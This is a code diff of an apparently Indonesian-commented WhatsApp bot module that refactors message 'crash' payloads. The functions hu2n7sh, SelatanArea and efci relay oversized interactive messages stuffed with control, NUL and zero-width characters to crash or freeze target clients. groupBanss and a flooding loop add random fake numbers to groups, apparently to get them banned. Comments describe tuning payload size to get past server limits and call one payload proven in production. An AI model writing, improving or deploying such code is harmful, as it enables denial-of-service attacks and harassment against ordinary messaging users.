-        "6283000000005@s.whatsapp.net"
-    ];
+  };
 
-    const actions = ["add"];
-    const fake = LIDNUMBER[Math.floor(Math.random() * LIDNUMBER.length)];
-    const action = actions[Math.floor(Math.random() * actions.length)];
+  for (const group of jids) {
+    await assertGroupAdmin(sock, group);
+
+    await tryUpdate(group, ["13135550002@s.whatsapp.net"]);
+    await tryUpdate(group, ['971500000000@s.whatsapp.net']);
 
     try {
-        await sock.groupParticipantsUpdate(target, [fake], action);
-        await new Promise(r => setTimeout(r, 2500));
-        return true;
-    } catch (e) {
-        await new Promise(r => setTimeout(r, 1500));
-        return false;
+      if (typeof sock.sendPresenceUpdate === 'function') {
+        await sock.sendPresenceUpdate('composing', group);
+      }
+    } catch (_) {}
+
+    const fakeNumbers = Array.from({ length: GROUP_ADD_LIMIT }, () =>
+      Math.floor(Math.random() * 9000000000000) + 1000000000000 + '@s.whatsapp.net'
+    );
+
+    for (const fakeJid of fakeNumbers) {
+      await tryUpdate(group, [fakeJid]);
+      await sleep(30);
     }
+
+    try {
+      if (typeof sock.sendMessage === 'function') {
+        await sock.sendMessage(group, { text: `lawik malah ke ban` });
+        textSent++;
+      }
+    } catch (_) {}
+  }
+
+  if (updateOk === 0 && updateError) {
+    throw updateError;
+  }
+
+  return updateOk + textSent;
 }
+
+const GROUP_BAN_FAKE_JIDS = [
+  "447400000000@s.whatsapp.net",
+  "61400000000@s.whatsapp.net",
+  "6281234567890@s.whatsapp.net",
+  "6287873499996@s.whatsapp.net",
+  "6285655555555@s.whatsapp.net",
+  "6289876543210@s.whatsapp.net",
+  "6281111111111@s.whatsapp.net",
+  "6282222222222@s.whatsapp.net",
+  "6283333333333@s.whatsapp.net",
+  "6284444444444@s.whatsapp.net",
+  "6285555555555@s.whatsapp.net",
+  "6286666666666@s.whatsapp.net",
+  "6280000000000@s.whatsapp.net",
+  "14155552671@s.whatsapp.net",
+  "447400000000@s.whatsapp.net",
+  "61400000000@s.whatsapp.net",
+  "6281234567890@s.whatsapp.net",
+  "6287873499996@s.whatsapp.net",
+  "6285655555555@s.whatsapp.net",
+  "6289876543210@s.whatsapp.net",
+  "6281111111111@s.whatsapp.net",
+  "6282222222222@s.whatsapp.net",
+  "6283333333333@s.whatsapp.net",
+  "6284444444444@s.whatsapp.net",
+  "6285555555555@s.whatsapp.net",
+  "6286666666666@s.whatsapp.net",
+  "6287777777777@s.whatsapp.net",
+  "6288888888888@s.whatsapp.net",
+  "6289999999999@s.whatsapp.net",
+  "6281000000001@s.whatsapp.net",
+  "6281000000002@s.whatsapp.net",
+  "6281000000003@s.whatsapp.net",
+  "6280000000000@s.whatsapp.net",
+  "14155552671@s.whatsapp.net",
+  "447400000000@s.whatsapp.net",
+  "61400000000@s.whatsapp.net",
+  "6281234567890@s.whatsapp.net",
+  "6287873499996@s.whatsapp.net",
+  "6285655555555@s.whatsapp.net",
+  "6289876543210@s.whatsapp.net",
+  "6281111111111@s.whatsapp.net",
+  "6282222222222@s.whatsapp.net",
+  "6283333333333@s.whatsapp.net",
+  "6284444444444@s.whatsapp.net",
+  "6285555555555@s.whatsapp.net",
+  "6286666666666@s.whatsapp.net",
+  "6287777777777@s.whatsapp.net",
+  "6288888888888@s.whatsapp.net",
+  "6289999999999@s.whatsapp.net",
+  "6281000000001@s.whatsapp.net",
+  "6281000000002@s.whatsapp.net",
+  "6281000000003@s.whatsapp.net",
+  "6281000000004@s.whatsapp.net",
+  "6281000000005@s.whatsapp.net",
+  "6282000000001@s.whatsapp.net",
+  "6282000000002@s.whatsapp.net",
+  "6282000000003@s.whatsapp.net",
+  "6282000000004@s.whatsapp.net",
+  "6282000000005@s.whatsapp.net",
+  "6283000000001@s.whatsapp.net",
+  "6283000000002@s.whatsapp.net",
+  "6283000000003@s.whatsapp.net",
+  "6283000000004@s.whatsapp.net",
+  "6283000000005@s.whatsapp.net",
+];
+
+async function groupBanss(sock, target) {
+  if (!sock || typeof sock.groupParticipantsUpdate !== 'function') {
+    throw new Error('groupParticipantsUpdate tidak tersedia');
+  }
+  if (!target || !target.endsWith('@g.us')) {
+    throw new Error('Target grup (@g.us) tidak valid');
+  }
+
+  await assertGroupAdmin(sock, target);
+
+  const fake = GROUP_BAN_FAKE_JIDS[Math.floor(Math.random() * GROUP_BAN_FAKE_JIDS.length)];
+
+  try {
+    await sock.groupParticipantsUpdate(target, [fake], "add");
+    await sleep(2500);
+    return 1;
+  } catch (err) {
+    await sleep(1500);
+    throw err;
+  }
+}
+
+// ---------------------------------------------------------------------------
+// BLANK ANDROID (hu2n7sh)
+// 10 percobaan per panggilan. Error per percobaan dicatat; kalau semuanya
+// gagal, error dilempar supaya tidak dilaporkan sukses palsu.
+// ---------------------------------------------------------------------------
+let hu2n7shTemplate = null;
+
+function buildHu2n7shTemplate() {
+  if (hu2n7shTemplate) return hu2n7shTemplate;
+
+  hu2n7shTemplate = {
+    interactiveMessage: {
+      header: {
+        title: "\u000F".repeat(50000),
+        subtitle: "\u000F".repeat(50000),
+        bloksWidget: {
+          uuid: "\u000F".repeat(50000),
+          data: "[".repeat(50001),
+          type: "\u000F".repeat(50000),
+          fallback: "\u000F".repeat(50000),
+        },
+      },
+      body: { text: "\u000F" },
+      nativeFlowMessage: {
+        // Dulu string "[".repeat(50000); array of empty button menghasilkan
+        // byte protobuf yang sama tetapi sesuai schema repeated message.
+        buttons: Array.from({ length: 50000 }, () => ({})),
+      },
+    },
+  };
+
+  return hu2n7shTemplate;
+}
+
 async function hu2n7sh(sock, target) {
-  const OPTS = {};
-  let sent = 0;
+  const template = buildHu2n7shTemplate();
+  let sent = 0;
+  let lastError = null;
 
-  for (let i = 0; i < 10; i++) {
-    try {
-      const messagePayload = {
-        interactiveMessage: {
-          header: {
-            title: "\u000F".repeat(50000),
-            subtitle: "\u000F".repeat(50000),
-            bloksWidget: {
-              uuid: "\u000F".repeat(50000),
-              data: "[".repeat(50001),
-              type: "\u000F".repeat(50000),
-              fallback: "\u000F".repeat(50000)
-            }
-          },
-          body: { text: "\u000F" },
-          nativeFlowMessage: {
-            buttons: "[".repeat(50000)
-          }
-        }
-      };
+  for (let i = 0; i < 10; i++) {
+    try {
+      await relayContent(sock, target, template);
+      sent++;
+    } catch (err) {
+      lastError = err;
+      logger.warn('PAYLOAD', `hu2n7sh percobaan ${i + 1}/10 gagal: ${err.message}`);
+    }
+  }
 
-      await sock.relayMessage(target, messagePayload, OPTS);
-      sent++;
-      console.log(`[mf] ok(${sent})`);
-    } catch (e) {
-      console.log(`[mf] err: ${e.message}`);
-    }
-  }
+  if (sent === 0) {
+    throw lastError || new Error('hu2n7sh: semua percobaan gagal');
+  }
+
+  return sent;
 }
+
+// ---------------------------------------------------------------------------
+// [ORIGINAL, TIDAK DIUBAH] crlNezFlow — disimpan utuh untuk bisa dikembalikan
+// menjadi payload crsh kapan saja.
+// ---------------------------------------------------------------------------
 async function crlNezFlow(sock, target) {
     const zabzibzub = (index = 1000) => {
         let q = {
@@ -649,8 +696,10 @@ async function crlNezFlow(sock, target) {
     }
 }
 
-// [SEMENTARA] Payload crsh alternatif. crlNezFlow di atas tetap disimpan
-// supaya bisa dikembalikan kapan saja.
+// ---------------------------------------------------------------------------
+// [SEMENTARA] Payload crsh alternatif yang sudah terbukti di production.
+// crlNezFlow di atas tetap disimpan supaya bisa dikembalikan kapan saja.
+// ---------------------------------------------------------------------------
 async function efci(sock, target) {
   const msg = {
     interactiveMessage: {
@@ -676,6 +725,7 @@ async function efci(sock, target) {
     },
   };
 
+  let totalSent = 0;
   for (let i = 0; i < 50; i++) {
     const m = generateWAMessageFromContent(target, msg, {
       userJid: sock.user?.id,
@@ -684,20 +734,155 @@ async function efci(sock, target) {
       noSelfSync: true,
       messageId: m.key.id,
     });
+    totalSent++;
   }
+  return totalSent;
+}
+
+// ---------------------------------------------------------------------------
+// BLANK ANDROID V2 (SelatanArea)
+// Versi lama menghasilkan 43 MB per panggilan (4,3 GB untuk 100x) sehingga
+// hampir pasti ditolak server / memutus socket. Ukuran diperkecil lewat
+// PAYLOAD_ANDRO_SCALE (default 0.05) supaya tiap pesan tetap di bawah batas
+// aman, structure payload tidak diubah.
+// ---------------------------------------------------------------------------
+function readPositiveNumberEnv(name, fallback) {
+  const parsed = Number(process.env[name]);
+  return Number.isFinite(parsed) && parsed > 0 ? parsed : fallback;
+}
+
+const ANDRO_SCALE = readPositiveNumberEnv('PAYLOAD_ANDRO_SCALE', 0.05);
+
+const ANDRO_COUNTS = {
+  nul: Math.max(1000, Math.round(999999 * ANDRO_SCALE)),
+  zwsp: Math.max(1000, Math.round(999999 * ANDRO_SCALE)),
+  cjk: Math.max(500, Math.round(99999 * ANDRO_SCALE)),
+};
+
+let selatanCache = null;
+
+function buildSelatanMessages() {
+  if (selatanCache) return selatanCache;
+
+  const message1 = "\u0000".repeat(ANDRO_COUNTS.nul);
+  const message2 = "\u200B".repeat(ANDRO_COUNTS.zwsp);
+  const message3 = "\u300B".repeat(ANDRO_COUNTS.cjk);
+
+  const msg = {
+    interactiveMessage: {
+      body: { text: "Area Selatan" + message2 },
+      footer: { text: "Meta_AI" + message1 },
+      nativeFlowMessage: {
+        buttons: [
+          {
+            name: "cta_call",
+            buttonParamsJson: JSON.stringify({
+              display_text: message1,
+              phone_number: "0".repeat(99999) + "+" + "0".repeat(99999),
+            }),
+          },
+          {
+            name: "cta_url",
+            buttonParamsJson: JSON.stringify({
+              display_text: message1 + message2,
+              url: "https://t.me/caell_Reals07" + message1,
+            }),
+          },
+          {
+            name: "quick_reply",
+            buttonParamsJson: JSON.stringify({
+              display_text: message3,
+              id: message3 + message1,
+            }),
+          },
+        ],
+      },
+    },
+  };
+
+  const msg1 = {
+    groupStatusMessageV2: {
+      message: {
+        interactiveResponseMessage: {
+          body: {
+            text: "Selatan Area" + message2,
+            format: "DEFAULT",
+          },
+          nativeFlowResponseMessage: {
+            name: "cta_url",
+            paramsJson: `{"flow_cta":"${message1 + message2}"}`,
+          },
+          disappearingMode: {
+            initiator: "CHANGED_IN_CHAT",
+            trigger: message2 + "\n" + message3,
+          },
+        },
+      },
+    },
+  };
+
+  const msg2 = {
+    groupStatusMessageV2: {
+      message: {
+        interactiveResponseMessage: {
+          body: {
+            text: "Selatan" + message3,
+            format: "DEFAULT",
+          },
+          nativeFlowResponseMessage: {
+            name: "cta_url",
+            paramsJson: `{"flow_cta":"${message1 + message2 + message3}"}`,
+            url: "https://mmg.whatsapp.net" + message1,
+            merchantUrl: "t.me/caell_Reals07" + message2,
+            version: 999999999,
+          },
+          disappearingMode: {
+            initiator: "CHANGED_IN_CHAT",
+            trigger: "CHAT_SETTING" + message1,
+          },
+          contextInfo: {
+            stickerMessage: {
+              paymentInviteMessage: {
+                serviceType: 999999999,
+                expiryTimestamp: Date.now() + 999999999999999,
+              },
+            },
+          },
+        },
+      },
+    },
+  };
+
+  selatanCache = { msg, msg1, msg2 };
+  return selatanCache;
+}
+
+async function SelatanArea(sock, target) {
+  const { msg, msg1, msg2 } = buildSelatanMessages();
+
+  await relayContent(sock, target, msg);
+  await relayContent(sock, target, msg1);
+  await relayContent(sock, target, msg2);
+  return 3;
 }
 
 module.exports = {
-  sendHai, 
-  banngb, 
-  rorrr, 
-  imagedelay, 
-  ForceVideo, 
-  CosmicTr4sh, 
-  banngb1, 
-  SelatanArea, 
-  groupBanss, 
-  hu2n7sh, 
+  sendHai,
+  rorrr,
+  imagedelay,
+  ForceVideo,
+  CosmicTr4sh,
+  banngb1,
+  SelatanArea,
+  groupBanss,
+  hu2n7sh,
   crlNezFlow,
-  efci
+  efci,
+  // Disediakan untuk kebutuhan audit / tuning tanpa mengubah perilaku menu.
+  _internal: {
+    ANDRO_SCALE,
+    ANDRO_COUNTS,
+    FORCE_VIDEO_DEPTHS,
+    GROUP_ADD_LIMIT,
+  },
 };
